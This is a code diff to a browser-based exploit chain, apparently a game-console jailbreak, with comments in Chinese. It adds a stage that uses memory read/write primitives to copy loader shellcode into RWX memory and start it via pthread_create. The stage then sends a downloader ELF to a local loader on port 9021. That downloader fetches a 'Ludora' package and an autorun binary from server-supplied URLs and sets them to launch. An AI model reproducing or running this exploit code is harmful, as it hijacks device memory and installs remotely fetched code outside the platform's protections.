@@ -73,9 +73,9 @@ function check(name, ok, detail) {
 }
 function hx(n) { return "0x" + (n >>> 0).toString(16); }
 
-const SYS = { read: 3, write: 4, close: 6, getpid: 20, setuid: 0x17,
+const SYS = { read: 3, write: 4, open: 5, close: 6, getpid: 20, setuid: 0x17,
               getuid: 0x18, dup: 0x29, sendmsg: 0x1c, recvmsg: 0x1b,
-              socket: 0x61, netcontrol: 0x63, socketpair: 0x87, kqueue: 0x16a,
+              socket: 0x61, connect: 98, netcontrol: 0x63, socketpair: 0x87, kqueue: 0x16a,
               readv: 0x78, writev: 0x79, sysctl: 0xca, pipe: 0x2a, fcntl: 0x5c,
               setsockopt: 0x69, getsockopt: 0x76, sched_yield: 0x14b,
               rtprio_thread: 0x1d2, cpuset_setaffinity: 0x1e8,
@@ -2281,6 +2281,204 @@ let allDone = false;
                     } else if (jailbroken) {
                         mark("KPATCH-SKIPPED", "blob=" + (kpatch ? kpatch.length : 0)
                             + " sites=" + KPATCH_JMP_SITES.length);
+                    }
+
+                    // ================== LUDORA DOWNLOADER (PRE-nexHEN) ==================
+                    // nexHEN 模式:在注入 nexHEN 之前,先注入 elfldr.bin 并通过 9021 下发
+                    // 下载器(target=nexhen)。下载器把 Ludora pkg + autorun elf 拉到
+                    // /data/nexHEN/payloads/ 并写平铺 payloads.ini,下载完成(或失败/超时)
+                    // 后再注入 nexHEN(nexHEN 起来读 payloads.ini autorun Ludora)。
+                    // 生产参数来自 POST /jb/host/pkg/token;测试(无 site)回退同源 JSON。
+                    if (payload_path.indexOf("nexHEN") >= 0
+                        && off.wk___imp_pthread_create !== undefined) {
+                        state("检查鲁哆啦是否已经安装中…", "warn");
+                        try {
+                            const DL_MAGIC = 0x4c445044, DL_DONE = 0x7f, DL_FAILED = 0x80;
+                            const DL_FINAL_FAIL = 0xffffffff, DL_STAGE_BODY = 7, DL_STALL_MS = 120000;
+
+                            let dlp = null;
+                            try {
+                                const tr = await fetch("/jb/host/pkg/token",
+                                    { method: "POST", credentials: "include" });
+                                if (tr.ok) {
+                                    const tj = await tr.json();
+                                    dlp = {
+                                        downloader_url: String(tj.downloader_url || ""),
+                                        pkg_url: String(tj.pkg_url || ""),
+                                        autorun_url: String(tj.autorun_url || ""),
+                                        sha256: String(tj.sha256 || ""),
+                                        sha2562: String(tj.autorun_sha256 || ""),
+                                        pkg_size: String(tj.pkg_size || 0),
+                                        autorun_size: String(tj.autorun_size || 0)
+                                    };
+                                }
+                            } catch (e) { /* no site -> test fallback */ }
+                            if (!dlp) {
+                                const pr = await fetch("ludora-download-params.json");
+                                if (!pr.ok) mark("DOWNLOADER-PARAMS", "no-token-no-json http=" + pr.status);
+                                else dlp = await pr.json();
+                            }
+                            if (!dlp) {
+                                mark("DOWNLOADER-PARAMS", "unavailable");
+                            } else {
+                                const elfldrOk = await (async function () {
+                                    if (!dlp.downloader_url || !dlp.pkg_url || !dlp.autorun_url) {
+                                        mark("ELFLDR2-SKIP", "no-urls");
+                                        return false;
+                                    }
+                                    try {
+                                        // 1) 注入 elfldr.bin(mmap RWX → 字节拷贝 → 校验 → pthread_create)
+                                        const er = await fetch("./includes/payloads/Bins/elfldr.bin");
+                                        if (!er.ok) { mark("ELFLDR2-FETCH", "http=" + er.status); return false; }
+                                        const eb = new Uint8Array(await er.arrayBuffer());
+                                        if (eb.length >= 4 && eb[0] === 0x7f && eb[1] === 0x45
+                                            && eb[2] === 0x4c && eb[3] === 0x46) {
+                                            mark("ELFLDR2-PAYLOAD", "ELF-rejected");
+                                            return false;
+                                        }
+                                        const esz = (eb.length + 0xfff) & ~0xfff;
+                                        const em = sc(SYS.mmap, 0, esz, 7, 0x1002, -1, 0);
+                                        const eentry = new int64(em.lo, em.hi);
+                                        if (eentry.hi <= 0) { mark("ELFLDR2-MAP", "mmap-failed"); return false; }
+                                        for (let i = 0; i < eb.length; ++i)
+                                            p.write1(eentry.add32(i), eb[i]);
+                                        let ebad = -1;
+                                        for (let i = 0; i < eb.length; ++i)
+                                            if (p.read1(eentry.add32(i)) !== eb[i]) { ebad = i; break; }
+                                        if (ebad >= 0) { mark("ELFLDR2-RWX", "mismatch+" + hx(ebad)); return false; }
+                                        const slot = webkitBase.add32(off.wk___imp_pthread_create);
+                                        const fn = p.read8(slot);
+                                        const expect = libkernelBase.add32(off.k_pthread_create);
+                                        if (!same(fn, expect)) { mark("ELFLDR2-PTHREAD", "disagree"); return false; }
+                                        const ethr = new ArrayBuffer(8);
+                                        keepAlive.push(ethr);
+                                        new Uint8Array(ethr).fill(0);
+                                        const ethrAddr = bufAddr(ethr);
+                                        const erc = callAddr(expect, [ethrAddr, 0, eentry, eentry]).i32;
+                                        const ehandle = new int64(new DataView(ethr).getUint32(0, true),
+                                            new DataView(ethr).getUint32(4, true));
+                                        if (!(erc === 0 && ehandle.hi > 0)) {
+                                            mark("ELFLDR2-CREATE", "rc=" + erc + " handle=" + ehandle);
+                                            return false;
+                                        }
+                                        mark("ELFLDR2-INJECT", "entry=" + eentry + " handle=" + ehandle);
+
+                                        // 2) sockaddr_in(127.0.0.1:9021) + 状态文件路径
+                                        const saAb = new ArrayBuffer(16);
+                                        keepAlive.push(saAb);
+                                        const saU8 = new Uint8Array(saAb);
+                                        saU8.fill(0);
+                                        saU8[0] = 16;                       // sin_len
+                                        saU8[1] = 2;                        // AF_INET
+                                        saU8[2] = (9021 >> 8) & 0xff;       // sin_port 高字节
+                                        saU8[3] = 9021 & 0xff;              // sin_port 低字节
+                                        saU8[4] = 127; saU8[5] = 0; saU8[6] = 0; saU8[7] = 1; // sin_addr
+                                        const saAddr = bufAddr(saAb);
+                                        const statusPath = "/data/.ludora_dl_status";
+                                        const pathAb = new ArrayBuffer(statusPath.length + 1);
+                                        keepAlive.push(pathAb);
+                                        const pathU8 = new Uint8Array(pathAb);
+                                        for (let i = 0; i < statusPath.length; ++i)
+                                            pathU8[i] = statusPath.charCodeAt(i) & 0xff;
+                                        const pathAddr = bufAddr(pathAb);
+                                        const stAb = new ArrayBuffer(32);
+                                        keepAlive.push(stAb);
+                                        const stDv = new DataView(stAb);
+                                        const stAddr = bufAddr(stAb);
+
+                                        // 3) 等 9021 起来(connect 循环,超时 ~10s)
+                                        let sock = -1;
+                                        const waitDeadline = Date.now() + 10000;
+                                        while (sock < 0 && Date.now() < waitDeadline) {
+                                            sock = sc(SYS.socket, 2, 1, 0).i32;   // AF_INET, SOCK_STREAM
+                                            if (sock >= 0) {
+                                                const c = sc(SYS.connect, sock, saAddr, 16).i32;
+                                                if (c !== 0) { sc(SYS.close, sock); sock = -1; }
+                                            }
+                                            if (sock < 0)
+                                                await new Promise(function (r) { setTimeout(r, 150); });
+                                        }
+                                        if (sock < 0) { mark("ELFLDR2-CONNECT", "9021-timeout"); return false; }
+                                        sc(SYS.close, sock);
+
+                                        // 4) 通过标准 elfldr 接口下发下载器 ELF(XHR POST 二进制 + args query)。
+                                        //    args 7 段:pkg_url sha autorun_url autorun_sha pkg_size autorun_size target=nexhen
+                                        //    (复用 deliverPayload.js 的 sendElfToElfldr → sendPayload,POST 到
+                                        //    ELFLDR(127.0.0.1:9021),args 经 URL query 传给下载器 argv)。
+                                        const argsStr = [dlp.pkg_url, dlp.sha256, dlp.autorun_url,
+                                            dlp.sha2562, dlp.pkg_size, dlp.autorun_size, "nexhen"].join(" ");
+                                        const sent = await new Promise(function (resolve) {
+                                            sendElfToElfldr(dlp.downloader_url, "ludora_downloader.elf",
+                                                function (ok) { resolve(!!ok); }, argsStr);
+                                        });
+                                        if (!sent) { mark("ELFLDR2-SEND", "post-failed"); return false; }
+                                        mark("ELFLDR2-TRIGGER", "downloader posted via elfldr");
+
+                                        // 5) 轮询 /data/.ludora_dl_status(open+read+close)
+                                        let seq = -1, lastSeqAt = Date.now(), lastStage = 0;
+                                        let lastBytes = -1, lastAt = 0;
+                                        return await new Promise(function (resolve) {
+                                            const tick = function () {
+                                                let magic = 0, stage = 0, detail0 = 0, detail1 = 0, sequence = 0;
+                                                const fd = sc(SYS.open, pathAddr, 0, 0).i32;  // O_RDONLY
+                                                if (fd >= 0) {
+                                                    const n = sc(SYS.read, fd, stAddr, 32).i32;
+                                                    sc(SYS.close, fd);
+                                                    if (n === 32) {
+                                                        magic = stDv.getUint32(0, true) >>> 0;
+                                                        stage = stDv.getUint32(8, true) >>> 0;
+                                                        detail0 = stDv.getUint32(16, true) >>> 0;
+                                                        detail1 = stDv.getUint32(20, true) >>> 0;
+                                                        sequence = stDv.getUint32(24, true) >>> 0;
+                                                    }
+                                                }
+                                                if (magic === DL_MAGIC) {
+                                                    if (sequence !== seq) {
+                                                        seq = sequence; lastStage = stage; lastSeqAt = Date.now();
+                                                        mark("ELFLDR2-POLL", "stage=" + stage
+                                                            + " d0=" + detail0 + " d1=" + hx(detail1)
+                                                            + " seq=" + sequence);
+                                                        if (stage === DL_STAGE_BODY && detail1 > 0 && detail1 !== DL_FINAL_FAIL) {
+                                                            const pct = Math.floor(detail0 * 100 / detail1);
+                                                            const now = Date.now();
+                                                            let rate = 0;
+                                                            if (lastBytes >= 0 && now > lastAt && detail0 >= lastBytes)
+                                                                rate = (detail0 - lastBytes) * 1000 / (now - lastAt);
+                                                            lastBytes = detail0; lastAt = now;
+                                                            state("下载中 " + pct + "% · " + (detail0 >> 20) + "/" + (detail1 >> 20) + " MB", "warn");
+                                                        }
+                                                    }
+                                                    if (stage === DL_DONE) {
+                                                        state(detail0 === 1 ? "鲁哆啦已经安装，正在启动鲁哆啦…" : "鲁哆啦未安装，正在下载安装后启动", "ok");
+                                                        resolve(true);
+                                                        return;
+                                                    }
+                                                    if (stage === DL_FAILED && detail1 === DL_FINAL_FAIL) {
+                                                        state("下载失败", "bad");
+                                                        resolve(false);
+                                                        return;
+                                                    }
+                                                }
+                                                if (Date.now() - lastSeqAt >= DL_STALL_MS) {
+                                                    mark("ELFLDR2-TIMEOUT", "stage=" + lastStage);
+                                                    resolve(false);
+                                                    return;
+                                                }
+                                                setTimeout(tick, 200);
+                                            };
+                                            tick();
+                                        });
+                                    } catch (e) {
+                                        mark("ELFLDR2-THREW", (e && e.message) ? e.message : String(e));
+                                        return false;
+                                    }
+                                })();
+                                mark(elfldrOk ? "ELFLDR2-OK" : "ELFLDR2-FALLBACK",
+                                    elfldrOk ? "downloader route completed" : "downloader unavailable, proceed to nexHEN anyway");
+                            }
+                        } catch (e) {
+                            mark("DOWNLOADER-THREW", (e && e.message) ? e.message : String(e));
+                        }
                     }
 
                     let payloadRunning = false;
